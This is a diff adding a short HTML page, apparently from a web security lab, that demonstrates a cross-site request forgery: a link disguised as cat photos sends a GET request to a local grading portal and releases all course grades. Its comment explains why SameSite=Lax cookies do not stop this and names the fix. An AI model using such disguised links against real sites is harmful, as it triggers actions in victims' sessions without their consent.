@@ -1,0 +1,14 @@
+<!doctype html>
+<!-- Part 3, step 17. A single harmless-looking link. Releasing grades is a GET
+     on the VULNERABLE portal (the HTTP-method bypass of step 8), so one click
+     releases every CMPS 215 grade.
+     This is why SameSite=Lax alone does NOT help: Lax still sends the session
+     cookie on a top-level GET navigation like clicking a link. The real fix is
+     making the action POST-only AND requiring a CSRF token. -->
+<html>
+<head><meta charset="utf-8"><title>Cute cat photos</title></head>
+<body>
+  <h1>Cute cat photos</h1>
+  <p><a href="http://127.0.0.1:5002/staff/release/1">Click here for 10 adorable kittens</a></p>
+</body>
+</html>
